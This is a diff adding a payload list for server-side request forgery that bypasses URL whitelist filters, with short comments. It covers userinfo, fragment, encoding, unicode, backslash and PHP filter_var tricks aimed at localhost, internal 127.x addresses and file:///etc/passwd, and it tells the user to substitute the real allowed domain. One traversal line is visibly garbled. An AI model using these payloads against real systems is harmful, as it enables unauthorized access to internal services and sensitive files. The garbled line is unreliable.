@@ -1,0 +1,35 @@
+# URL-structure / parser-confusion bypasses — for whitelist filters that check
+# "does the host contain target.com" rather than fully parsing the URL the way
+# the actual fetcher will. Replace target.com with the real allowed domain.
+
+# --- userinfo / credentials trick ---
+http://localhost@target.com
+http://foo@127.0.0.1:80@target.com/
+
+# --- fragment trick (some clients ignore everything after #) ---
+http://localhost#@target.com
+http://127.0.0.1:80#@target.com/
+
+# --- double-encoded fragment (if raw # is rejected) ---
+http://localhost%2523@target.com/admin
+
+# --- space injection (curl / urllib parsing quirks) ---
+http://foo@127.0.0.1 @target.com/
+
+# --- unicode normalization (dodge naive dot/dot-dot blocklists) ---
+http://127。0。0。1
+http://target.com/sandbox/ＮＮ/passwd
+
+# --- extension bypass (fake extension after # or ? to satisfy a surface check) ---
+file:///etc/passwd#.js
+
+# --- backslash / multi-@ parser divergence (Orange Tsai "A New Era of SSRF") ---
+http://127.1.1.1:80\@127.2.2.2:80/
+http://127.1.1.1:80\@@127.2.2.2:80/
+http://127.1.1.1:80:\@@127.2.2.2:80/
+http://127.1.1.1:80#\@127.2.2.2:80/
+http:127.0.0.1/
+
+# --- PHP filter_var(FILTER_VALIDATE_URL) quirks (PHP <= 7.0.25-era) ---
+http://test???test.com
+0://evil.com:80;http://google.com:80/
